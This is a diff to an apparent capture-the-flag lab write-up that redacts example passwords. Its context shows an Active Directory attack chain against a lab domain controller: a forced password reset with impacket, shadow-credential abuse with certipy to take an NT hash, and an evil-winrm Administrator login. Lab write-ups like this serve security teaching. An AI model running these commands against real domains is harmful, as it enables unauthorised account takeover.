@@ -151,7 +151,7 @@ BloodHound shows alt.svc has GenericAll over the `Yorinobu` account. GenericAll 
 We reset Yorinobu's password with impacket:
 
 ```
-impacket-changepasswd hacksmarter.local/Yorinobu:@10.0.22.128 -newpass 'NewPass123!' -altuser alt.svc -altpass 'REDACTED' -reset
+impacket-changepasswd hacksmarter.local/Yorinobu:@10.0.22.128 -newpass 'REDACTED' -altuser alt.svc -altpass 'REDACTED' -reset
 ```
 
 ![Forced password reset for Yorinobu](/assets/img/hacksmarter-arasaka/09.png)
@@ -167,7 +167,7 @@ GenericWrite lets us write attributes such as `msDS-KeyCredentialLink`, which en
 Certipy's `shadow auto` does the whole flow in one step: it adds a key credential, authenticates with it, retrieves the account's NT hash, then cleans up.
 
 ```
-certipy shadow auto -u Yorinobu@hacksmarter.local -p 'NewPass123!' -account Soulkiller.svc -dc-ip 10.0.22.128 -ns 10.0.22.128
+certipy shadow auto -u Yorinobu@hacksmarter.local -p 'REDACTED' -account Soulkiller.svc -dc-ip 10.0.22.128 -ns 10.0.22.128
 ```
 
 ![Certipy shadow auto recovering the Soulkiller.svc hash](/assets/img/hacksmarter-arasaka/11.png)
@@ -197,7 +197,7 @@ The Administrator password is expired, so Kerberos refuses to issue a TGT. Certi
 With the password reset we log in over WinRM as Administrator.
 
 ```
-evil-winrm -i 10.0.22.128 -u Administrator -p 'NewAdminPass123!'
+evil-winrm -i 10.0.22.128 -u Administrator -p 'REDACTED'
 ```
 
 ![WinRM session as Administrator](/assets/img/hacksmarter-arasaka/15.png)
